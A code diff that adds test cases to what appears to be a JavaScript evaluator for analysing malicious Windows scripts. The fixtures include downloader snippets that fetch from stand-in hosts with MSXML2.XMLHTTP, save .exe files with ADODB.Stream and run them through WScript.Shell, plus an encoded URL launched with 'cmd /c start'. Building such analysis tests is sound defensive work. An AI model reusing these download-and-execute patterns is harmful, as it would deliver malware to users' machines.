@@ -285,6 +285,15 @@ const JS = {
   'an array no longer known converted in a loop, sixteen toStrings that loop': { tag: 'js', src: () => Array.from({ length: 16 }, (_, i) => 'function T' + i + '() {} T' + i + '.prototype.toString = function () { var s = ""; for (var i = 0; i < 300; i++) s += "a"; return s; };').join('\n') + '\nvar j = []; eval("1"); if (Math.random()) j.push(1); var t; for (var i = 0; i < 100000; i++) t = j + "";' },
   'a reviver of sixteen in a loop': { tag: 'js', src: () => 'var k = 0, cb = []; for (var j = 0; j < 16; j++) cb.push(function (a, b) { var s = 0; for (var i = 0; i < 300; i++) s += i; k = s + j; return b; }); eval("1"); for (var i = 0; i < 100000; i++) JSON.parse("{}", cb[i % 16]);' },
   'arguments written in a loop in a function called often': { tag: 'js', src: () => 'function f(a, b, c) { for (var i = 0; i < 100; i++) { arguments[i % 3] = i; a = b; } return a; } eval("1"); for (var k = 0; k < 30000; k++) f(1, 2, 3);' },
+  // Functions handed to calls the evaluator does not follow run as arms
+  // (`Vm.handed`): nested, handing themselves on, in loops.
+  'callbacks of calls not followed, sixteen deep, in a loop': { tag: 'js', src: () => 'var u = WScript.Arguments(0), x = 0; eval("1"); for (var k = 0; k < 2000; k++) ' + 'u(function () { x++; '.repeat(16) + '}); '.repeat(16) },
+  'a callback that hands itself to a call not followed, in a loop': { tag: 'js', src: () => 'var u = WScript.Arguments(0), x = 0; function g() { u(g); u([g, g], { valueOf: g }); x++; } eval("1"); for (var k = 0; k < 100000; k++) u(g);' },
+  'a sort of a lost array with a comparator, in a loop': { tag: 'js', src: () => 'var a = [], x = 0; a[WScript.Arguments(0)] = 1; eval("1"); for (var k = 0; k < 100000; k++) a.sort(function (p, q) { x++; return p < q ? 1 : -1; });' },
+  // Files past the cap, each with the answers of many requests; paths of
+  // the characters a path's key escapes (`keyText`).
+  'files past the cap, each holding many answers': { tag: 'js', src: () => 'var s = new ActiveXObject("ADODB.Stream"); s.Open(); s.Type = 2; for (var r = 0; r < 64; r++) { var x = new ActiveXObject("MSXML2.XMLHTTP"); x.open("GET", "http://h" + r + ".example/", false); x.send(); s.WriteText(x.responseText); }\neval("1"); for (var k = 0; k < 6000; k++) s.SaveToFile("C:\\\\t\\\\f" + k + ".exe", 2); for (var k = 0; k < 6000; k++) new ActiveXObject("WScript.Shell").Run("C:\\\\t\\\\f" + k + ".exe a b c");' },
+  'paths of the characters a key escapes': { tag: 'js', src: () => 'var x = new ActiveXObject("MSXML2.XMLHTTP"); x.open("GET", "http://h.example/", false); x.send(); var s = new ActiveXObject("ADODB.Stream"); s.Open(); s.Type = 1; s.Write(x.responseBody); var p = new Array(2000).join("\\u0000\\u0001\\u0002\\u0003");\neval("1"); for (var k = 0; k < 300; k++) { s.SaveToFile(p + k, 2); new ActiveXObject("WScript.Shell").Run("cmd /c " + p + k + " " + p); }' },
 };
 
 // Shapes whose cost must stay linear in their nesting, each with the most
@@ -327,6 +336,10 @@ const COST = {
       + "var exports = {}; Object.defineProperty(exports, '__esModule', { value: true }); exports.c = new C(1);\n"
       + "var u = exports.c.run([105,117,117,113,59,48,48,113,98,122,109,112,98,101,47,102,121,98,110,113,109,102,48,116,117,98,104,102,51,47,107,116]);\n"
       + "new ActiveXObject('WScript.Shell').Run('cmd /c start ' + u);" },
+  'JS: callbacks of calls not followed, eight deep, before the payload': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'var w = WScript.Arguments(0), x = 0;\n' + 'w(function () { x++; '.repeat(8) + '}); '.repeat(8) + '\n' + JS_TAIL },
+  'JS: a callback that hands itself to a call not followed, before the payload': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'var w = WScript.Arguments(0), x = 0; function g() { w(g); if (x) w(function () { g(); }); x++; }\nw(g);\n' + JS_TAIL },
   'JS: an array no longer known converted, a toString that calls, a reviver': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
     src: () => 'function U(p) { this.p = p; } U.prototype.toString = function () { return this.p.join(""); };\nvar j = []; if (WScript.Arguments.length) j.push(1); var t = j + "";\n'
       + 'var c = JSON.parse("{}", function (k, v) { return v; });\n' + JS_TAIL },
